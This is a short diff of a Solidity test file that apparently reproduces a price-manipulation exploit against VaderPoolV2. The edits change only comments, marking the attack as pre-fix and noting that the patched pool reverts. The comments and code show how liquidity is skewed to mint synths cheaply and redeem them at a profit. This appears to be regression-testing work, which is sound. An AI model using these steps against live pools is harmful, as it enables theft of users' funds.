@@ -2113,7 +2113,7 @@ contract LPProvider {
     }
 }
 
-// Real-source exploit: VaderPoolV2 prices synth mint AND redemption off manipulable
+// Real-source exploit: pre-fix VaderPoolV2 priced synth mint AND redemption off manipulable
 // spot reserves. The attacker spikes reserveForeign with lopsided liquidity, mints
 // synths cheaply, unwinds the liquidity to crash the redemption price, redeems the
 // synths for a large amount of native, then rebalances via the real router so it ends
@@ -2160,7 +2160,7 @@ contract Exploit {
 
         // 1. Lopsided liquidity spikes reserveForeign (native looks valuable to mint against).
         uint256 attackerLP = pool.mintFungible(IERC20(address(foreignAsset)), 1 ether, fBig, address(this), address(this));
-        // 2. Mint synths cheaply against the manipulated spot reserves.
+        // 2. Mint synths cheaply against the manipulated spot reserves (patched pool: no external mintSynth, reverts).
         uint256 minted = IVaderPoolV2Synths(address(pool)).mintSynth(IERC20(address(foreignAsset)), d, address(this), address(this));
         Synth synth = Synth(address(factory.synths(IERC20(address(foreignAsset)))));
         // 3. Unwind the liquidity, crashing reserveForeign back down (native now "cheap").
